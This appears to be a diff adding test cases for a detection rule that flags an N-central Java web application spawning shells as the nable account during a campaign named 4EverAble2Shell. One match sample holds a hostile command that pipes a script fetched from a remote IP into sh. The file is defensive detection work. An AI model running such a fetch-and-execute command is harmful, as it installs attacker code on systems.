@@ -1,0 +1,17 @@
+# N-central 4EverAble2Shell stage 1: web application runs "sh -c" as nable
+match:
+  - name: Axis class load runs the downloader through sh -c
+    event: {ParentImage: /usr/lib/jvm/jre/bin/java, Image: /bin/sh, User: nable, CommandLine: "sh -c curl -s http://157.20.241.16:8080/jup.sh | sh"}
+  - name: bash variant
+    event: {ParentImage: /opt/nable/java/bin/java, Image: /usr/bin/bash, User: nable, CommandLine: "bash -c id"}
+no_match:
+  - name: same process tree as root (not the web application account)
+    event: {ParentImage: /usr/lib/jvm/jre/bin/java, Image: /bin/sh, User: root, CommandLine: "sh -c /usr/sbin/logrotate /etc/logrotate.conf"}
+  - name: nable account runs a shell from cron, not from Java
+    event: {ParentImage: /usr/sbin/crond, Image: /bin/sh, User: nable, CommandLine: "sh -c /opt/nable/bin/backup.sh"}
+  - name: Java starts a helper binary, not a shell
+    event: {ParentImage: /usr/lib/jvm/jre/bin/java, Image: /usr/bin/openssl, User: nable, CommandLine: "openssl x509 -in cert.pem -noout -dates"}
+known_false_negative:
+  - name: payload runs Python directly instead of a shell
+    reason: "The rule watches for shells. A payload that starts python3 (T1059.006 is listed for this campaign) without sh -c is missed. Pair with the miner and persistence rules."
+    event: {ParentImage: /usr/lib/jvm/jre/bin/java, Image: /usr/bin/python3, User: nable, CommandLine: "python3 -c import urllib.request"}
